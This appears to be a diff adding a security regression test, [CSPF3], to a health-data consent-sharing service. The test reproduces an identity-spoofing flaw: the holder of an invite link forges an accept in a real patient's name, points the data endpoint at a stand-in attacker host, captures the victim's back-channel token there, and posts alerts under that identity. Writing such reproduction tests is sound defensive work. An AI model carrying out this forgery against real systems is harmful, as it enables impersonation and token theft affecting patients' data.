@@ -28,7 +28,12 @@ const require = createRequire(import.meta.url);
  * answering for `EVIL_HOST`): its offer names a real account of this core.
  * [CSPF2] boundary: on an honest requester core, an account holder cannot
  * rewrite the identity its core stamped on its own offer (trigger fields are
- * overwritten at mint, the stored offer is unknown to update / delete).
+ * overwritten at mint, the stored offer is unknown to update / delete, a
+ * second offer in the offer stream makes the accept fail).
+ * [CSPF3] mirror on the requester side: the accept's `content.from` is taken
+ * as written by the holder of the capability token, unbound to the host of
+ * the `grantedAccess.apiEndpoint` it carries (a relationship that already
+ * exists is protected, see [CN95]; a new one is not).
  *
  * Pattern C, one core, the fetch shim of cmc-second-accept.
  */
@@ -326,5 +331,67 @@ describe('[CSPF] cmc requester identity taken from the offer content (reproducti
     assert.ok((await accessesOf(patient)).some((a) => a.id === real.grant.id), 'bob\'s grant is still live');
     this.test.title += ' (second offer write: ' + second.status + (second.body?.error?.id ? ' ' + second.body.error.id : '') +
       '; accept: ' + settled.content.status + (settled.content.failure?.reason ? ' ' + settled.content.failure.reason : '') + ')';
+  });
+
+  it('[CSPF3] mirror: a holder of an invite link accepts it in the name of a real account of another core: the requester records that account and delivers its back-channel to the holder\'s host', async function () {
+    const scope = APP_ROOT + ':cspf3';
+    // The real patient's identity, as this core names its own accounts.
+    const real = await realBobGrant(APP_ROOT + ':cspf3-premise');
+    const patientIdentity = { username: patient.username, host: real.grant.clientData.cmc.counterparty.host };
+
+    // bob publishes an invite; its link reaches the attacker (any holder of
+    // the link: an open link, a forwarded single-use link).
+    const req = await publishRequest(bob, scope);
+    const capabilityId = req.content.capabilityId;
+    const capToken = decodeURIComponent(new URL(req.content.capabilityUrl).username);
+    const deliveriesBefore = evil.deliveries.length;
+
+    // The holder writes the accept itself, naming the patient, with a
+    // "granted access" on a host it controls.
+    const accRes = await coreRequest.post(bob.eventsPath).set('Authorization', capToken).send({
+      streamIds: [':_cmc:_internal:responses:' + capabilityId],
+      type: 'consent/accept-cmc',
+      content: {
+        from: patientIdentity,
+        capabilityId,
+        grantedAccess: { apiEndpoint: 'https://' + cuid() + '@' + EVIL_HOST + '/' },
+      },
+    });
+    assert.strictEqual(accRes.status, 201, JSON.stringify(accRes.body));
+
+    const { getMall } = require('mall');
+    const mall = await getMall();
+    const content = await pollUntil('forged accept settled', async () => {
+      const c = (await mall.events.getOne(bob.username, accRes.body.event.id))?.content;
+      return (c?.status === 'failed' || c?.status === 'completed') ? c : null;
+    });
+    assert.strictEqual(content.status, 'completed', 'FLAW: the forged accept completes: ' + JSON.stringify(content));
+
+    // FLAW (a): bob's core holds a relationship with "the patient" on this scope,
+    // pointing at the attacker's host.
+    const rel = (await accessesOf(bob)).find((a) => a.clientData?.cmc?.role === 'counterparty' &&
+      a.clientData.cmc.counterparty?.username === patient.username && a.clientData.cmc.capabilityId === capabilityId);
+    assert.ok(rel != null, 'FLAW: bob holds a relationship labelled ' + patient.username);
+    assert.strictEqual(rel.clientData.cmc.counterparty.host, patientIdentity.host);
+    assert.ok(rel.clientData.cmc.counterparty.apiEndpoint.includes(EVIL_HOST), 'FLAW: "the patient\'s" data endpoint is the attacker\'s host');
+
+    // FLAW (b): bob's back-channel (create on bob's inbox, contribute on the
+    // relationship's channels) is delivered to the attacker's host.
+    const bc = await pollUntil('back-channel delivered to the attacker', async () =>
+      evil.deliveries.slice(deliveriesBefore).find((d) => d.body?.type === 'consent/back-channel-cmc') ?? null);
+    assert.deepStrictEqual(bc.body.content.from, { username: bob.username, host: patientIdentity.host });
+    const bcToken = new URL(bc.body.content.apiEndpoint).username;
+    assert.strictEqual(bcToken, rel.token, 'FLAW: the attacker holds bob\'s back-channel token for "the patient"');
+
+    // FLAW (c): through that token, the attacker posts an alert on the
+    // relationship's collector stream: bob's app files it under "the patient".
+    const collector = rel.permissions.find((p) => typeof p.streamId === 'string' && p.streamId.includes(':collectors:'));
+    assert.ok(collector != null, 'the relationship has a collector channel: ' + JSON.stringify(rel.permissions));
+    const alert = await coreRequest.post(bob.eventsPath).set('Authorization', bcToken).send({
+      streamIds: [collector.streamId],
+      type: 'notification/alert-cmc',
+      content: { code: 'cspf3', level: 'info', title: { en: 'cspf3' }, body: { en: 'written by the link holder' } },
+    });
+    assert.strictEqual(alert.status, 201, 'FLAW: the link holder writes on "the patient\'s" channel: ' + JSON.stringify(alert.body));
   });
 });
